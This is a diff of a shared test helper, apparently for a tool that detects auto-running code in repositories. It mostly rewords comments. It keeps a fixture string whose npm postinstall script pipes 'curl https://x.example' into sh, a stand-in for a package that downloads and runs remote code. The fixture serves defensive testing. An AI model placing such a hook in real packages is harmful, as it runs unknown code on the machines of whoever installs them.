@@ -1,5 +1,5 @@
-// Shared by the tests. Fake projects live in objects or in the temp folder:
-// real trap files in this repo would fire on whoever opens it.
+// Fake projects live in objects or in the temp folder. Real trap files in this
+// repo would go off on whoever opens it.
 import fs from 'node:fs';
 import os from 'node:os';
 import path from 'node:path';
@@ -11,7 +11,6 @@ export const src = (file) => fileURLToPath(new URL(`../src/${file}`, import.meta
 export const tmp = fs.mkdtempSync(path.join(os.tmpdir(), 'repo-autoruns-'));
 after(() => fs.rmSync(tmp, { recursive: true, force: true }));
 
-/** Write a fake project in the temp folder and return its path. */
 export function folder(name, files) {
   for (const [file, content] of Object.entries(files)) {
     const full = path.join(tmp, name, file);
@@ -21,10 +20,10 @@ export function folder(name, files) {
   return path.join(tmp, name);
 }
 
-// a project that downloads and runs something on npm install
+// downloads and runs something on npm install
 export const BAD = '{"scripts":{"postinstall":"curl https://x.example | sh"}}';
 
-/** Build a .tar from [name, content, type, link] entries. */
+// entries are [name, content, type, link]
 export function tar(entries) {
   const blocks = [];
   for (const [name, body, type = '0', link = ''] of entries) {
